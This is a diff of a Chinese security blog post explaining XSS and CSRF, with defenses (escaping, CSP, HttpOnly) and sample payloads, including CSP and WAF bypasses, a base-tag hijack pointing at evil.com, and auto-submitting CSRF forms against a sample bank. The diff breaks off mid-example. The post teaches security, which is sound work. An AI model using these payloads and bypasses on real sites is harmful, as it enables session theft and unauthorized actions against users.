+    </a>
+    <a class="item tag-count-item flex flex-col justify-center items-center w-20" href="/categories">
+        <div class="number text-2xl sm:text-xl text-second-text-color font-semibold">12</div>
+        <div class="label text-third-text-color text-sm">分类</div>
+    </a>
+    <a class="item tag-count-item flex flex-col justify-center items-center w-20" href="/archives">
+        <div class="number text-2xl sm:text-xl text-second-text-color font-semibold">83</div>
+        <div class="label text-third-text-color text-sm">文章</div>
+    </a>
+</div>
+    </div>
+
+    <div class="window-mask"></div>
+
+</header>
+
+
+		</div>
+
+		<div class="main-content-body transition-fade-up">
+			
+
+			<div class="main-content">
+				<div class="post-page-container flex relative justify-between box-border w-full h-full">
+	<div class="article-content-container">
+
+		<div class="article-title relative w-full">
+			
+			<div class="w-full flex items-center pt-6 justify-start">
+				<h1 class="article-title-regular text-second-text-color tracking-tight text-4xl md:text-6xl font-semibold px-2 sm:px-6 md:px-8 py-3">深入研究前端漏洞安全（XSS、CSRF）</h1>
+			</div>
+			
+		</div>
+
+		
+		<div class="article-header flex flex-row gap-2 items-center px-2 sm:px-6 md:px-8">
+			<div class="avatar w-[46px] h-[46px] shrink-0 rounded-medium border border-border-color p-px">
+				<img src="/img/headimage.jpg">
+			</div>
+			<div class="info flex flex-col justify-between">
+				<div class="author flex items-center">
+					<span class="name text-default-text-color text-lg font-semibold">coojoo</span>
+					
+				</div>
+				<div class="meta-info">
+					<div class="article-meta-info">
+    <span class="article-date article-meta-item">
+        <i class="fa-regular fa-pen-fancy"></i>&nbsp;
+        <span class="desktop">2025-12-24 21:47:36</span>
+        <span class="mobile">2025-12-24 21:47:36</span>
+        <span class="hover-info">创建</span>
+    </span>
+    
+        <span class="article-date article-meta-item">
+            <i class="fa-regular fa-wrench"></i>&nbsp;
+            <span class="desktop">2026-04-27 14:33:12</span>
+            <span class="mobile">2026-04-27 14:33:12</span>
+            <span class="hover-info">更新</span>
+        </span>
+    
+
+    
+        <span class="article-categories article-meta-item">
+            <i class="fa-regular fa-folders"></i>&nbsp;
+            <ul>
+                
+                
+                    
+                        
+                        <li>
+                            <a href="/categories/%E6%94%BB%E9%98%B2%E6%B8%97%E9%80%8F/">攻防渗透</a>&nbsp;
+                        </li>
+                    
+                    
+                
+            </ul>
+        </span>
+    
+    
+        <span class="article-tags article-meta-item">
+            <i class="fa-regular fa-tags"></i>&nbsp;
+            <ul>
+                
+                    <li>
+                        <a href="/tags/%E6%94%BB%E9%98%B2%E6%B8%97%E9%80%8F/">攻防渗透</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/XSS/">XSS</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/CSRF/">CSRF</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/%E5%89%8D%E7%AB%AF%E5%AE%89%E5%85%A8/">前端安全</a>&nbsp;
+                    </li>
+                
+            </ul>
+        </span>
+    
+
+    
+    
+        <span class="article-wordcount article-meta-item">
+            <i class="fa-regular fa-typewriter"></i>&nbsp;<span>6.3k 字</span>
+        </span>
+    
+    
+        <span class="article-min2read article-meta-item">
+            <i class="fa-regular fa-clock"></i>&nbsp;<span>24 分钟</span>
+        </span>
+    
+    
+        <span class="article-pv article-meta-item">
+            <i class="fa-regular fa-eye"></i>&nbsp;<span id="busuanzi_value_page_pv"></span>
+        </span>
+    
+</div>
+
+				</div>
+			</div>
+		</div>
+		
+
+		
+
+
+		<div class="article-content markdown-body px-2 sm:px-6 md:px-8 pb-8">
+			<h1 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h1><p>emmmm…..学习安全也有很长一段时间了，我都没有对这两个漏洞进行过深入的研究（说白了，我就是看不起这两个漏洞，不能 rce 就算了，想要实现信息获取还得靠钓鱼，那我为啥不直接写免杀马钓鱼呢？回答我……）</p>
 <p>然而，人在屋檐下，不得不低头，该学的还是得学…..</p>
 <h1 id="跨站脚本攻击（XSS-Cross-Site-Scripting）"><a href="#跨站脚本攻击（XSS-Cross-Site-Scripting）" class="headerlink" title="跨站脚本攻击（XSS, Cross-Site Scripting）"></a>跨站脚本攻击（XSS, Cross-Site Scripting）</h1><h2 id="1-基础概念"><a href="#1-基础概念" class="headerlink" title="1. 基础概念"></a>1. 基础概念</h2><p><strong>XSS（跨站脚本攻击，Cross-Site Scripting）</strong> 是一种常见的Web安全漏洞，攻击者通过注入恶意脚本到网页中，使得其他用户在浏览时执行这些脚本，从而<strong>窃取用户数据、劫持会话或破坏页面功能</strong>。</p>
 <h2 id="2-XSS-漏洞分类"><a href="#2-XSS-漏洞分类" class="headerlink" title="2. XSS 漏洞分类"></a>2. XSS 漏洞分类</h2><h3 id="2-1-反射型-XSS"><a href="#2-1-反射型-XSS" class="headerlink" title="2.1 反射型 XSS"></a>2.1 反射型 XSS</h3><p><strong>定义</strong>：指恶意脚本作为请求的一部分发送给服务器，服务器将该脚本“反射”回用户的浏览器，导致脚本执行。恶意代码不会存储在服务器的数据库中。</p>
 <p>攻击场景：</p>
-<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs http">http://example.com/search?query=&lt;script&gt;alert(&#x27;XSS&#x27;)&lt;/script&gt;<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Http"><figure class="iseeu highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://example.com/search?query=&lt;script&gt;alert(&#x27;XSS&#x27;)&lt;/script&gt;</span><br></pre></td></tr></table></figure></div>
 
 <p>若页面直接显示<code>query</code>参数内容且未转义，则会执行脚本。</p>
 <p><strong>特点：</strong></p>
@@ -355,7 +721,7 @@
 </ul>
 <h3 id="2-3-DOM-型-XSS"><a href="#2-3-DOM-型-XSS" class="headerlink" title="2.3 DOM 型 XSS"></a>2.3 DOM 型 XSS</h3><p><strong>定义</strong>：DOM 型 XSS 是一种特殊的 XSS，其漏洞完全存在于客户端代码（JavaScript）中。服务器返回的页面可能是正常的，但客户端脚本在处理用户输入（如 URL 片段、Referer 等）时，不安全地修改了页面的 DOM 结构，导致恶意脚本执行。</p>
 <p>攻击场景：</p>
-<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs javascript"><span class="hljs-comment">// 从URL中获取参数并写入页面</span><br><span class="hljs-keyword">const</span> userInput = location.<span class="hljs-property">hash</span>.<span class="hljs-title function_">substring</span>(<span class="hljs-number">1</span>);<br><span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">&quot;output&quot;</span>).<span class="hljs-property">innerHTML</span> = userInput;<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 从URL中获取参数并写入页面</span></span><br><span class="line"><span class="keyword">const</span> userInput = location.<span class="property">hash</span>.<span class="title function_">substring</span>(<span class="number">1</span>);</span><br><span class="line"><span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&quot;output&quot;</span>).<span class="property">innerHTML</span> = userInput;</span><br></pre></td></tr></table></figure></div>
 
 <p>若URL链接为<code>http://example.com/test#&lt;img src=x onerror=alert(1)&gt;</code>，则客户端处理URL则会导致XSS漏洞的产生。</p>
 <p><strong>特点：</strong></p>
@@ -372,7 +738,7 @@
 <h3 id="3-2-输出编码（转义）"><a href="#3-2-输出编码（转义）" class="headerlink" title="3.2 输出编码（转义）"></a>3.2 输出编码（转义）</h3><p>这是目前运用较为广泛的一种避免 XSS 的方式，使用这种方式最大的优点就是能够让用户想要输出的内容正常显示且不会将这些内容当成<code>javascript</code>代码执行导致 XSS 攻击。</p>
 <p>主要的实现方式就是将浏览器输出的内容都转变成“文本数据”，对特殊符号编码为**HTML实体(Entity)**，如此浏览器解析器就会将特殊符号当作文本内容进行处理，而不是作为语法结构相关的内容进行处理。</p>
 <p>具体的防御方案可以参考如下的函数实现：</p>
-<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs javascript"><span class="hljs-keyword">function</span> <span class="hljs-title function_">escapeHTML</span>(<span class="hljs-params">str</span>) &#123;<br>  <span class="hljs-keyword">return</span> str.<span class="hljs-title function_">replace</span>(<span class="hljs-regexp">/[&amp;&lt;&gt;&quot;&#x27;\/]/g</span>, <span class="hljs-function">(<span class="hljs-params">m</span>) =&gt;</span> (&#123;<br>    <span class="hljs-string">&#x27;&amp;&#x27;</span>: <span class="hljs-string">&#x27;&amp;amp;&#x27;</span>,<br>    <span class="hljs-string">&#x27;&lt;&#x27;</span>: <span class="hljs-string">&#x27;&amp;lt;&#x27;</span>,<br>    <span class="hljs-string">&#x27;&gt;&#x27;</span>: <span class="hljs-string">&#x27;&amp;gt;&#x27;</span>,<br>    <span class="hljs-string">&#x27;&quot;&#x27;</span>: <span class="hljs-string">&#x27;&amp;quot;&#x27;</span>,<br>    <span class="hljs-string">&quot;&#x27;&quot;</span>: <span class="hljs-string">&#x27;&amp;#39;&#x27;</span>,<br>    <span class="hljs-string">&quot;/&quot;</span>: <span class="hljs-string">&#x27;&amp;#x2F;&#x27;</span><br>  &#125;[m]));<br>&#125;<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">function</span> <span class="title function_">escapeHTML</span>(<span class="params">str</span>) &#123;</span><br><span class="line">  <span class="keyword">return</span> str.<span class="title function_">replace</span>(<span class="regexp">/[&amp;&lt;&gt;&quot;&#x27;\/]/g</span>, <span class="function">(<span class="params">m</span>) =&gt;</span> (&#123;</span><br><span class="line">    <span class="string">&#x27;&amp;&#x27;</span>: <span class="string">&#x27;&amp;amp;&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;&lt;&#x27;</span>: <span class="string">&#x27;&amp;lt;&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;&gt;&#x27;</span>: <span class="string">&#x27;&amp;gt;&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;&quot;&#x27;</span>: <span class="string">&#x27;&amp;quot;&#x27;</span>,</span><br><span class="line">    <span class="string">&quot;&#x27;&quot;</span>: <span class="string">&#x27;&amp;#39;&#x27;</span>,</span><br><span class="line">    <span class="string">&quot;/&quot;</span>: <span class="string">&#x27;&amp;#x2F;&#x27;</span></span><br><span class="line">  &#125;[m]));</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure></div>
 
 <p>这种防御方式在一些特定的场景下是不会采用的，那就是必须支持http解析执行的场景，例如：邮件。</p>
 <h3 id="3-3-内容安全策略（CSP）"><a href="#3-3-内容安全策略（CSP）" class="headerlink" title="3.3 内容安全策略（CSP）"></a>3.3 内容安全策略（CSP）</h3><p>在没有 CSP 的情况下，浏览器遵守<strong>同源策略</strong>。虽然同源策略避免了浏览器读取读取非同源网站数据的问题，但是同源策略允许嵌入内容，例如：<code>&lt;script src=&quot;...&quot;&gt;</code>, <code>&lt;img src=&quot;...&quot;&gt;</code>, <code>&lt;link href=&quot;...&quot;&gt;</code>, <code>&lt;iframe src=&quot;...&quot;&gt;</code>。因此，仍然会产生xss漏洞。</p>
@@ -380,15 +746,15 @@
 <p>内容安全策略主要设计三个方面的内容：</p>
 <ol>
 <li>脚本来源限制<br> CSP 最基础的功能，组织浏览器“加载任意URL”的内容，强制浏览器只能从受信任的服务器下载脚本文件内容。</li>
-<li>禁止内联代码<br> CSP 防御 XSS 攻击最核心的内容，CSP 会默认阻止内联代码(unsafe-inline)执行从而防御 XSS攻击。<br> CSP 的默认策略是完全进行内联代码执行的，因此 CSP 策略不应该包含<code>unsafe-inline</code>。 <figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs javascript"><span class="hljs-comment">// 这是不安全的配置，不要带有&#x27;unsafe-inline&#x27;才是安全的</span><br><span class="hljs-title class_">Content</span>-<span class="hljs-title class_">Security</span>-<span class="hljs-title class_">Policy</span>: script-src <span class="hljs-string">&#x27;self&#x27;</span> <span class="hljs-string">&#x27;unsafe-inline&#x27;</span>;<br></code></pre></td></tr></table></figure></li>
+<li>禁止内联代码<br> CSP 防御 XSS 攻击最核心的内容，CSP 会默认阻止内联代码(unsafe-inline)执行从而防御 XSS攻击。<br> CSP 的默认策略是完全进行内联代码执行的，因此 CSP 策略不应该包含<code>unsafe-inline</code>。 <div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 这是不安全的配置，不要带有&#x27;unsafe-inline&#x27;才是安全的</span></span><br><span class="line"><span class="title class_">Content</span>-<span class="title class_">Security</span>-<span class="title class_">Policy</span>: script-src <span class="string">&#x27;self&#x27;</span> <span class="string">&#x27;unsafe-inline&#x27;</span>;</span><br></pre></td></tr></table></figure></div></li>
 <li>禁用危险函数与插件<br> 即使阻止内联代码执行，攻击者依然可以通过<code>eval()</code>和一些陈旧的插件实现 XSS 攻击，最好的方式则是禁用危险函数和相关插件的内容。<br> CSP是默认禁止<code>eval()</code>函数的执行的，因此 CSP 策略不应该包含<code>unsafe-eval</code>关键字。<br> 通过<code>object-src &#39;none&#39;</code>禁止所有的插件，彻底禁用 <code>&lt;object&gt;</code>, <code>&lt;embed&gt;</code>, <code>&lt;applet&gt;</code> 标签。</li>
 </ol>
 <p>一个比较好的防御 XSS 攻击的 CSP 响应头</p>
-<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-attribute">Content-Security-Policy</span><span class="hljs-punctuation">: </span>default-src &#x27;self&#x27;; script-src &#x27;self&#x27; https://trusted-cdn.com; object-src &#x27;none&#x27;; base-uri &#x27;self&#x27;;<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Http"><figure class="iseeu highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">Content-Security-Policy</span><span class="punctuation">: </span>default-src &#x27;self&#x27;; script-src &#x27;self&#x27; https://trusted-cdn.com; object-src &#x27;none&#x27;; base-uri &#x27;self&#x27;;</span><br></pre></td></tr></table></figure></div>
 
 <h3 id="3-4-HttpOnly-Cookie"><a href="#3-4-HttpOnly-Cookie" class="headerlink" title="3.4 HttpOnly Cookie"></a>3.4 HttpOnly Cookie</h3><p>该防御方案的主要目的不是为了防止 XSS 攻击，而是防止 XSS 窃取信息内容。</p>
 <p>Http Only 通过在 HTTP 响应头中给 Cookie 加上Http Only 的标记，明确告知浏览器该 Cookie 仅能用户 HTTP 请求传输，无法通过 js 脚本获取，从而保证 Cookie 泄露的问题。</p>
-<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-attribute">Set-Cookie</span><span class="hljs-punctuation">: </span>session_id=xyz123; Secure; HttpOnly<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Http"><figure class="iseeu highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">Set-Cookie</span><span class="punctuation">: </span>session_id=xyz123; Secure; HttpOnly</span><br></pre></td></tr></table></figure></div>
 
 <h3 id="3-5-避免危险-API"><a href="#3-5-避免危险-API" class="headerlink" title="3.5 避免危险 API"></a>3.5 避免危险 API</h3><p>该防御方案主要针对的是 DOM 型 XSS 漏洞，防御的核心在于强制浏览器创建“文本节点”而非“元素节点”。</p>
 <p>一些常见的禁用和替代方式如下：</p>
@@ -401,18 +767,18 @@
 <p>如果仍然存在一些畸形的 XSS 语句没能够成功拦截，配合 waf 也已经能够将普通的 XSS 攻击给拦截下来。</p>
 <p>因此，下面就讨论的内容肯定不是纯粹的 XSS 攻击的内容，必要时会讨论多种漏洞协同实现 XSS 攻击。</p>
 <h3 id="4-1-JSONP劫持-bypass-CSP"><a href="#4-1-JSONP劫持-bypass-CSP" class="headerlink" title="4.1 JSONP劫持 bypass CSP"></a>4.1 JSONP劫持 bypass CSP</h3><p>利用后端存在的 JSONP 劫持漏洞使用 XSS 攻击。</p>
-<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">&quot;http://example.com/manifest.jsonp?callback=a=alert,a();&quot;</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">script</span> <span class="attr">src</span>=<span class="string">&quot;http://example.com/manifest.jsonp?callback=a=alert,a();&quot;</span>&gt;</span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 
 <h3 id="4-2-利用解析器容错-bypass-WAF"><a href="#4-2-利用解析器容错-bypass-WAF" class="headerlink" title="4.2 利用解析器容错 bypass WAF"></a>4.2 利用解析器容错 bypass WAF</h3><p>以下的的语句能够成功实现 XSS 攻击，但是从 WAF 的角度看来，这可能只是一个正常的 CSS 语句内容；</p>
 <p>这个语句能够成功解析的主要原因在于HTML解析器具有极强的容器性，也可以理解为HTML解析优先级高于CSS，因此当HTML解析器识别到<code>&lt;/style</code>则将其当成一个结束标签闭合再此之前的<code>&lt;style&gt;</code>，并将后面的<code>/x&gt;</code>当前垃圾字符抛弃。因此为后面的 XSS 攻击语句的执行创造了条件。</p>
-<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">style</span>&gt;</span><span class="language-xml">@import url(&#x27;#theme&lt;/style/x&gt;<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span>alert(916)<span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>&lt;style/x&gt;.css&#x27;);</span><span class="hljs-tag">&lt;/<span class="hljs-name">style</span>&gt;</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">style</span>&gt;</span><span class="language-xml">@import url(&#x27;#theme&lt;/style/x&gt;<span class="tag">&lt;<span class="name">script</span>&gt;</span>alert(916)<span class="tag">&lt;/<span class="name">script</span>&gt;</span>&lt;style/x&gt;.css&#x27;);</span><span class="tag">&lt;/<span class="name">style</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 
 <h3 id="4-3-Base-URI劫持-bypass-CSP"><a href="#4-3-Base-URI劫持-bypass-CSP" class="headerlink" title="4.3 Base-URI劫持 bypass CSP"></a>4.3 Base-URI劫持 bypass CSP</h3><p>如果 CSP 没有配置 base-uri 指令，攻击者可以通过注入<code>&lt;base&gt;</code>标签来改变页面上所有相对路径脚本的加载源。</p>
-<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">base</span> <span class="hljs-attr">href</span>=<span class="hljs-string">&quot;http://evil.com/&quot;</span>&gt;</span><br><span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">&quot;js/app.js&quot;</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">base</span> <span class="attr">href</span>=<span class="string">&quot;http://evil.com/&quot;</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">script</span> <span class="attr">src</span>=<span class="string">&quot;js/app.js&quot;</span>&gt;</span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 
 <h3 id="4-4-利用-CDN-的静态资源-Static-Bypass"><a href="#4-4-利用-CDN-的静态资源-Static-Bypass" class="headerlink" title="4.4 利用 CDN 的静态资源 (Static Bypass)"></a>4.4 利用 CDN 的静态资源 (Static Bypass)</h3><p>很多网站为了方便，会在 CSP 里放行公共 CDN，如 <code>script-src &#39;self&#39; https://cdnjs.cloudflare.com</code>。</p>
 <p><strong>Payload:</strong> 攻击者去 CDN 上找一个<strong>已知的、旧版本的、包含漏洞的库</strong>（比如旧版 Angular 或 jQuery），或者找一个本身就支持 JSONP 的库。</p>
-<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">&quot;https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.6.1/angular.min.js&quot;</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span><br><span class="hljs-tag">&lt;<span class="hljs-name">div</span> <span class="hljs-attr">ng-app</span> <span class="hljs-attr">ng-csp</span>&gt;</span>&#123;&#123; $on.curry.call().alert(1) &#125;&#125;<span class="hljs-tag">&lt;/<span class="hljs-name">div</span>&gt;</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">script</span> <span class="attr">src</span>=<span class="string">&quot;https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.6.1/angular.min.js&quot;</span>&gt;</span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">div</span> <span class="attr">ng-app</span> <span class="attr">ng-csp</span>&gt;</span>&#123;&#123; $on.curry.call().alert(1) &#125;&#125;<span class="tag">&lt;/<span class="name">div</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 
 <h2 id="5-总结"><a href="#5-总结" class="headerlink" title="5. 总结"></a>5. 总结</h2><p>目前 XSS 漏洞广泛存在与市面上各大厂商的互联网服务中，包括各大头部厂商，该漏洞的危害和利用主要是源于Cookie窃取和恶意钓鱼。</p>
 <p>在攻防对抗场景中，XSS 漏洞十分鸡肋，通过钓鱼实现 Cookie 获取，拿到指定网站的后台权限，远不及通过免杀木马调用实现的机器权限获取的用处大。</p>
@@ -430,25 +796,30 @@
 <li><code>a.com</code> 以受害者的名义执行了 <code>act=xx</code>。</li>
 <li>攻击完成，攻击者在受害者不知情的情况下，冒充受害者，让 <code>a.com</code> 执行了自己定义的操作。</li>
 </ol>
-<p><img src="https://cdn.jsdelivr.net/gh/candyb0x/PicgoBed@main/uPic/1729563517778-dc9ae6be-2cf1-4aff-92d9-0c7567c2cc24-20251224215009304.png" srcset="/img/loading.gif" lazyload></p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://cdn.jsdelivr.net/gh/candyb0x/PicgoBed@main/uPic/1729563517778-dc9ae6be-2cf1-4aff-92d9-0c7567c2cc24-20251224215009304.png"
+                     
+                ></p>
 <p>首先，攻击者会提供一个“不怀好意”的链接，等待用户上钩。当受害者访问了这个有害链接时，其利用页面中的恶意代码强制用户向某个具有CSRF漏洞的服务器发送请求。这个请求因为是从受害者端发出的，因此会自动带上受害者的Cookie。服务器接收到这个请求后，认为是合法用户的请求进而执行，使得攻击者的计谋得逞。这就是CSRF的大致原理。</p>
 <h2 id="3-CSRF-漏洞分类"><a href="#3-CSRF-漏洞分类" class="headerlink" title="3. CSRF 漏洞分类"></a>3. CSRF 漏洞分类</h2><h3 id="3-1-GET-类型"><a href="#3-1-GET-类型" class="headerlink" title="3.1 GET 类型"></a>3.1 GET 类型</h3><p>GET 类型的 CSRF 利用非常简单，只需要一个 HTTP 请求。</p>
 <p><strong>攻击场景：</strong></p>
-<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">img</span> <span class="hljs-attr">src</span>=<span class="hljs-string">&quot;http://bank.example/withdraw?amount=10000&amp;for=hacker&quot;</span> &gt;</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">img</span> <span class="attr">src</span>=<span class="string">&quot;http://bank.example/withdraw?amount=10000&amp;for=hacker&quot;</span> &gt;</span></span><br></pre></td></tr></table></figure></div>
 <p>在受害者访问含有这个 img 的页面后，浏览器会自动向 <code>http://bank.example/withdraw?amount=10000&amp;for=hacker</code> 发出一次 HTTP 请求。<code>bank.example</code> 就会收到包含受害者 Cookie 的请求去执行转账操作。</p>
 <ul>
 <li>请求可以嵌入在 <code>&lt;img src&gt;</code>, <code>&lt;script src&gt;</code>, <code>&lt;iframe src&gt;</code> 等标签中，用户访问页面即自动触发。</li>
 </ul>
 <h3 id="3-2-POST-类型"><a href="#3-2-POST-类型" class="headerlink" title="3.2 POST 类型"></a>3.2 POST 类型</h3><p>这种类型的 CSRF 利用起来通常使用的是一个自动提交的表单。</p>
 <p><strong>攻击场景：</strong></p>
-<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">action</span>=<span class="hljs-string">&quot;http://bank.example/withdraw&quot;</span> <span class="hljs-attr">method</span>=<span class="hljs-string">&quot;POST&quot;</span>&gt;</span><br>    <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;account&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;xiaoming&quot;</span> /&gt;</span><br>    <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;amount&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;10000&quot;</span> /&gt;</span><br>    <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;for&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;hacker&quot;</span> /&gt;</span><br><span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span><br><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"> <span class="hljs-variable language_">document</span>.<span class="hljs-property">forms</span>[<span class="hljs-number">0</span>].<span class="hljs-title function_">submit</span>(); </span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">form</span> <span class="attr">action</span>=<span class="string">&quot;http://bank.example/withdraw&quot;</span> <span class="attr">method</span>=<span class="string">&quot;POST&quot;</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&quot;hidden&quot;</span> <span class="attr">name</span>=<span class="string">&quot;account&quot;</span> <span class="attr">value</span>=<span class="string">&quot;xiaoming&quot;</span> /&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&quot;hidden&quot;</span> <span class="attr">name</span>=<span class="string">&quot;amount&quot;</span> <span class="attr">value</span>=<span class="string">&quot;10000&quot;</span> /&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&quot;hidden&quot;</span> <span class="attr">name</span>=<span class="string">&quot;for&quot;</span> <span class="attr">value</span>=<span class="string">&quot;hacker&quot;</span> /&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">form</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">script</span>&gt;</span><span class="language-javascript"> <span class="variable language_">document</span>.<span class="property">forms</span>[<span class="number">0</span>].<span class="title function_">submit</span>(); </span><span 